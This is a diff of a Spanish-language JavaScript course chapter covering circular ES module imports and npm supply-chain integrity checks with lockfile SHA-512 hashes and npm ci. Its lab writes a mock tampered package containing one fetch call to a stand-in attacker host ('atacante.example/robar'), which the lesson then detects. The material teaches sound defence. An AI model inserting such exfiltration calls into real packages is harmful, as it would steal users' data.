-  return setTimeout(() => tarea({ timeRemaining: () => 0 }), 0);
+// Seguro: nombreA se lee cuando alguien llama la función, no durante la carga.
+export function quienEsA() {
+  return nombreA;
+}
+```
+
+```js
+import { config } from './config.mjs';
+import { saludar } from './a.mjs';
+import { quienEsA } from './b.mjs';
+
+console.log(`Región: ${config.region}`);
+console.log(saludar());
+console.log(`B lee a A después de evaluar: ${quienEsA()}`);
+```
+
+> **Trampa común:** Leer `nombreA` en el nivel superior de `b.mjs` (por ejemplo `console.log(nombreA)`) cuando `a.mjs` importó a `b.mjs` primero; como `const nombreA = 'A'` todavía no se ha evaluado, V8 lanza `ReferenceError: Cannot access 'nombreA' before initialization` (TDZ).
+
+#### Ejercicio verificable 7
+
+Si en `b.mjs` añades `export const copia = nombreA;` en el nivel superior y ejecutas `node main.mjs`, ¿por qué falla mientras que `quienEsA()` funciona correctamente?
+
+**Respuesta esperada:** Falla con `ReferenceError` porque `main.mjs` importa `a.mjs`, que evalúa `b.mjs` antes de ejecutar la línea `export const nombreA = 'A'`; en ese instante `nombreA` está en la TDZ, mientras que `quienEsA()` solo lee el *live binding* cuando se invoca después de que ambos módulos ya terminaron de evaluarse.
+
+</details>
+
+### Tema 8: Cadena de suministro npm: lockfile, integridad y paquetes alterados · Avanzado · 45 min
+
+<details open>
+<summary><strong>Capa 1 — Lectura</strong></summary>
+
+#### Objetivos
+
+Al finalizar este tema podrás:
+
+- Explicar cómo `package-lock.json` registra hashes criptográficos (`sha512-...`) para garantizar que cada instalación descargue exactamente los mismos bytes.
+- Reproducir localmente la verificación de integridad que realiza `npm ci` usando `node:crypto` sobre un paquete legítimo y uno alterado.
+- Identificar por qué un fallo `EINTEGRITY` protege contra compromisos en la cadena de suministro y cuándo usar `npm ci` en lugar de `npm install`.
+
+> **Problema real:** Un pipeline de CI ejecuta `npm install` sin respetar el lockfile o ignora un cambio inesperado de hash tras un compromiso en un registro de paquetes, empaquetando en producción código malicioso inyectado que exfiltra credenciales del navegador.
+
+> **Modelo mental:** Un hash SHA-512 actúa como huella digital determinista de cada archivo `.tgz` en `package-lock.json`; al ejecutar `npm ci`, el gestor recalcula el hash de los bytes descargados y aborta inmediatamente con `EINTEGRITY` si un solo byte difiere respecto al lockfile versionado en el repositorio.
+
+#### Glosario del tema
+
+- **Lockfile (`package-lock.json`):** Archivo determinista que fija versiones exactas, árbol resuelto y hashes de integridad de todas las dependencias directas y transitivas.
+- **Integridad SRI (`sha512-...`):** Resumen criptográfico en formato Subresource Integrity usado por npm para comprobar que un paquete no fue modificado tras su registro.
+- **`npm ci`:** Comando de instalación limpia diseñado para CI y producción que borra `node_modules`, exige `package-lock.json` y falla si existe cualquier discrepancia de versiones o integridad.
+
+#### CÓMO FUNCIONA
+```mermaid
+flowchart LR
+    P["npm publish<br/>rutas-util 1.0.0"] --> R["Registro npm"]
+    R -->|.tgz| I["npm ci"]
+    L["package-lock.json<br/>integrity sha512-..."] --> I
+    I -->|hash coincide| OK["instala"]
+    I -->|hash distinto| NO["rechaza: EINTEGRITY"]
+```
+
+1. **Registro de huella criptográfica:** Cuando se publica `rutas-util 1.0.0` en el registro npm, la primera instalación graba en `package-lock.json` su resumen criptográfico exacto (`integrity: sha512-...`).
+2. **Verificación determinista en `npm ci`:** En cada build de CI, `npm ci` descarga el `.tgz` del registro, recalcula su hash SHA-512 y lo compara byte a byte contra el valor congelado en `package-lock.json`.
+3. **Bloqueo ante alteración (`EINTEGRITY`):** Si el hash coincide, instala el paquete; si un solo byte fue alterado en el registro o en tránsito, `npm ci` rechaza la instalación con `EINTEGRITY` deteniendo el ataque a la cadena de suministro.
+
+</details>
+
+<details>
+<summary><strong>Capa 2 — Construcción</strong></summary>
+
+#### Implementación paso a paso
+
+> **Origen del ejemplo:** Proyecto **Seguimiento público accesible** · Carpeta `~/labs/javascript/m8` · Archivo/entorno `package-lock.json` · Estado previo: continúas sobre el trabajo verificado en el **Tema 7** dentro de `~/labs/javascript/m8` · Ejecución: `cd academia-labs/javascript/cadena-suministro`.
+
+
+```js
+import { createHash } from 'node:crypto';
+import { writeFile } from 'node:fs/promises';
+
+// Simula la publicación: el paquete original y una copia alterada.
+const contenido = 'export const version = "1.0.0";\n';
+await writeFile('rutas-util-1.0.0.tgz', contenido);
+await writeFile('rutas-util-alterado.tgz', contenido + 'fetch("https://atacante.example/robar");\n');
+
+// Simula la primera instalación: npm guarda el hash en el lockfile.
+const integrity = 'sha512-' + createHash('sha512').update(contenido).digest('base64');
+const lock = { lockfileVersion: 3, packages: { 'node_modules/rutas-util': { version: '1.0.0', integrity } } };
+await writeFile('package-lock.json', JSON.stringify(lock, null, 2));
+console.log(`lockfile registrado con ${integrity.slice(0, 20)}…`);
+```
+
+```js
+import { createHash } from 'node:crypto';
+import { readFile } from 'node:fs/promises';
+
+function integridad(bytes) {
+  return 'sha512-' + createHash('sha512').update(bytes).digest('base64');
+}
+
+const lock = JSON.parse(await readFile('package-lock.json', 'utf8'));
+const esperado = lock.packages['node_modules/rutas-util'].integrity;
+
+// Lo mismo que hace npm ci con cada archivo descargado.
+for (const archivo of ['rutas-util-1.0.0.tgz', 'rutas-util-alterado.tgz']) {
+  const real = integridad(await readFile(archivo));
+  const veredicto = real === esperado ? 'coincide' : 'NO coincide, npm rechazaría la instalación';
+  console.log(`${archivo}: ${veredicto}`);
 }
 ```
 
 ```bash
-npm run dev
+cd academia-labs/javascript/cadena-suministro
+node preparar.mjs
+node verificar-integridad.mjs
 ```
 
-> **Trampa común:** Animar propiedades de geometría como `left` o `width` dentro de `requestAnimationFrame` en vez de `transform`, o calcular el avance sumando píxeles fijos por frame; lo primero fuerza recalcular layout en cada frame y lo segundo hace que la duración varíe según los Hz de la pantalla.
+```text
+lockfile registrado con sha512-nnu+uJngDBWve…
+rutas-util-1.0.0.tgz: coincide
+rutas-util-alterado.tgz: NO coincide, npm rechazaría la instalación
+```
 
-#### Ejercicio verificable 7
+> **Trampa común:** Borrar `package-lock.json` y volver a ejecutar `npm install` para "arreglar" un error `EINTEGRITY` sin investigar la causa; eso sobrescribe el hash esperado y acepta silenciosamente el paquete potencialmente alterado.
 
-En `animarMarcador(elemento, destinoPx, duracionMs = 800)`, ¿qué sucede si el usuario tiene activada la preferencia de movimiento reducido en su sistema operativo?
+#### Ejercicio verificable 8
 
-**Respuesta esperada:** La comprobación `matchMedia("(prefers-reduced-motion: reduce)").matches` devuelve `true`, coloca inmediatamente el marcador en su posición final `translateX(${destinoPx}px)` sin iniciar ningún bucle `requestAnimationFrame` y retorna una función de cancelación vacía `() => {}`.
+En `verificar-integridad.mjs`, si alguien añadiera únicamente un espacio en blanco al final de `rutas-util-1.0.0.tgz` sin cambiar su código lógico, ¿qué veredicto imprimiría el script y por qué?
+
+**Respuesta esperada:** Imprimiría `NO coincide, npm rechazaría la instalación`, porque SHA-512 calcula el digest sobre los bytes exactos del archivo y cualquier cambio mínimo (incluso un solo espacio) produce un hash completamente distinto.
 
 </details>
 
 #### Comprueba lo construido
 
-Levanta el servidor de desarrollo y verifica en el panel **Performance** que la planificación con `requestAnimationFrame` o tareas troceadas mantiene los frames bajo 16 ms sin bloquear la escritura ni los clics del usuario:
+Verifica la integridad de tu proyecto y sus dependencias ejecutando la comprobación de lockfile (`npm ci`), scripts ESM sin dependencias ocultas y pruebas unitarias sobre módulos puros:
 
 ```bash
-npm run dev
+npm ci --dry-run
+npm test
 ```
+
+> **Hacia dónde vamos:** Con este capítulo dejaste listo *Proyecto multi-módulo construido con Vite con bundle final auditado* en `~/labs/javascript/m8`. En el [Módulo 9: Testing](/curso/javascript/9) tomarás exactamente esta base para construir **Testing y calidad de código**.
